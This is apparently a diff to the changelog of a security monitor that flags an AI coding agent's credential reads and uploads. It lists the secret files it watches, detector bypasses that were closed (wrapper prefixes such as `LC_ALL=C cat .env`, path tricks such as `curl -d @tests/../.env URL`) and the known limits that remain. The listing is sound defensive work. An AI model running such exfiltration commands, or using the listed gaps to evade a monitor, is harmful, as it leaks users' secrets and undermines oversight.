@@ -194,12 +194,18 @@ numbers refer to the GitHub repository.
   - Nothing develop reported is dropped. Each new reader runs in linear time (1 MB of crafted
     text under 0.1 s; commands over 64 KB are read on their first and last 32 KB).
 - Credential files by name, for Read and shell commands alike (#310 round 2):
-  `.env.<name>` (`.env.local`, `.env.production`, `.env.test`, ...) except committed
-  templates (a dotted part `example`, `sample`, `template`, `dist` or `defaults`), and
+  real environment files (`.env.local`, `.env.production`, `.env.prod`, `.env.staging`,
+  `.env.development`, `.env.dev`, `.env.preview`, `.env.<x>.local`), `.env.keys` and any
+  other one-word `.env.<name>` (`.env.bak`); not committed templates (a dotted part
+  `example`, `sample`, `template`, `dist` or `defaults`), test/CI values (`.env.test`,
+  `.env.ci`), code, data and schema files named after it (`.env.ts`, `.env.d.ts`,
+  `.env.json`, `.env.schema`, `.env.lock`, ...) or the encrypted `.env.vault`. Also
   `.git-credentials`, `.pgpass`, `.my.cnf`, `.boto`, `.s3cfg`, `.terraformrc`,
   `credentials.tfrc.json`, any `*credentials.json` (Claude Code's
   `~/.claude/.credentials.json`, gcloud ADC), `~/.docker/config.json`, `~/.kube/config`
-  and gh's `hosts.yml`. `is_sensitive_path` (and the raw `credential_accesses` counter)
+  and gh's `hosts.yml`, unless named or placed as test data (`mock_`, `fake_`, `dummy_`,
+  `sample_`, `test_`, `example` prefixes; `test(s)`, `fixtures`, `testdata`, `mocks`
+  directories). `is_sensitive_path` (and the raw `credential_accesses` counter)
   also matches a path with `.` and `..` resolved (`~/.aws/./credentials`). Detection grows:
   `Read .env.local` or `cat ~/.kube/config` is now `credential_access` (high, risk class),
   and a Read of one followed by a network action is `credential_exfil` like `.env`;
@@ -212,7 +218,9 @@ numbers refer to the GitHub repository.
 - Shell security reader, round-2 red team (#310):
   - Fewer false alarms from #310's new checks. Not a credential read: a grep that prints
     no file text (`grep -q|-c|-l|-L`, `--count`, `--files-with-matches`; rg's `-L` follows
-    links and still reads), an in-place `sed -i`, an exclusion glob (`rg --glob '!.env'`,
+    links and still reads), an in-place `sed -i` that prints nothing (with `--debug`, a
+    script file, a `w`/`W`/`e` command or flag or `/dev/std*`, it still reads), an
+    exclusion glob (`rg --glob '!.env'`,
     `grep --exclude=.env`), an option's value (`scp -i ~/.ssh/deploy_key`, `ssh -i`,
     `git -c core.sshCommand="ssh -i key"`, `cut -d= -f1`), and public or test material read
     by a command (`cat ~/.ssh/id_ed25519.pub`, `known_hosts`, `~/.ssh/config`, `cert.pem`,
@@ -221,21 +229,23 @@ numbers refer to the GitHub repository.
     ~/.ssh/id_ed25519.pub`, then a docs WebFetch) is no longer compromised: the
     `credential_exfil` finding is kept but lowered to medium, risk class,
     `details.lowered = "public_material"`. Any secret read before the network action keeps
-    it critical and named, and a lowered finding never hides a shell upload's critical one
-    in the same window.
+    it critical and named, a file a command copied a secret into is never lowered (`cp
+    ~/.ssh/id_rsa tests/fixtures/key.pem`, then Read it), and a lowered finding never
+    hides a shell upload's critical one in the same window.
   - Bypasses closed: assignments and wrappers before the program (`LC_ALL=C cat .env`,
     `sudo -u x`, `doas -u x`, `env -i`, `setsid`, `ionice -c3`, `nice -n 5`, `timeout 5s`,
     `stdbuf -o0`, `taskset`, `chrt`, `command`, `exec`, `builtin`, `nohup`), an empty
     pattern (`grep '' .env`, `sed '' .env`), and `.`/`..` through an exempt directory
     (`curl -d @tests/../.env URL`): exemptions are judged on the path with `~`/`$HOME` and
-    `.`/`..` resolved. `jq`/`yq` read files.
+    `.`/`..` resolved. `2>&1`, `&>` and `|&` no longer cut a pipeline. `jq`/`yq` read
+    files; `rsync` copies like `scp` (its sources are `credential_access`, high, as on
+    develop for `scp`; option values such as `--exclude .env` are never sources).
   - More uploads carry a credential: `Invoke-RestMethod`/`Invoke-WebRequest -Body
     (Get-Content .env -Raw)` or fed by a pipe (`Get-Content .env | irm ...`), `gh gist
-    create <file>` (or stdin), and `rsync <file or ~/.ssh, ~/.aws dir> host:` (option values
-    such as `--exclude .env` are never sources; a loopback host is not linked).
+    create <file>` (or stdin).
   - Known limits, unchanged: the middle of a command over 64 KB is not read; secrets in
     headers or URLs (`-H "X: $(cat .env)"`) are left to the secret scanner; `/dev/tcp`
-    redirects, `tar`/`mv` chains and `scp` to a host are not uploads; `chmod 644` still
+    redirects, `tar`/`mv` chains and `scp`/`rsync` to a host are not uploads; `chmod 644` still
     raises `privilege_escalation` (filed apart).
 - `hidden_instruction` now reports the most severe finding among the last 10 actions, not the
   first. The session keeps one `hidden_instruction`, so a lower finding returned first would
